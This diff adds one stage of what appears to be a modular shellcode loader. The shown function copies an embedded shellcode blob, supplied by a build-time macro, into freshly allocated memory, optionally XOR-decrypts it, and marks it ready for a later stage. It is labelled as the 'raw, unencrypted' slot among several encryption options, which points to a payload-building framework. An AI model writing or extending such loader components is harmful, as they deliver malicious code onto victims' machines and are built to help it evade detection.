@@ -1,0 +1,37 @@
+// Slot 1: None (Disabled - Raw unencrypted shellcode)
+// Bypasses encryption step, copies raw shellcode directly to context
+
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1: DISABLED (Raw Shellcode)]\n");
+
+#if HAS_SHELLCODE
+    // Use static storage to avoid stack overflow with large payloads
+    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+    size_t shellcode_size = sizeof(raw_shellcode);
+
+    ctx->shellcode = ctx->alloc_local
+        ? (unsigned char*)ctx->alloc_local(shellcode_size, PAGE_READWRITE)
+        : NULL;
+    if (ctx->shellcode) {
+        memcpy(ctx->shellcode, raw_shellcode, shellcode_size);
+#ifdef SHELLCODE_XOR_KEY
+        // Defensive: decrypt if pipeline encrypted the bytes (should not
+        // happen for SLOT_1_00_raw, but keeps template correct if config drifts)
+        unsigned char xor_key = SHELLCODE_XOR_KEY;
+        for (size_t i = 0; i < shellcode_size; i++) {
+            ctx->shellcode[i] ^= xor_key;
+        }
+        DBG("[DEBUG] Shellcode XOR decrypted\n");
+#endif
+        ctx->shellcode_size = shellcode_size;
+        ctx->ready = true;
+        DBG("[DEBUG] Raw shellcode prepared (%zu bytes)\n", shellcode_size);
+        DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+    } else {
+        DBG("[DEBUG] Failed to allocate memory for shellcode\n");
+    }
+#else
+    DBG("[DEBUG] No shellcode to prepare\n");
+    ctx->ready = true;
+#endif
+}
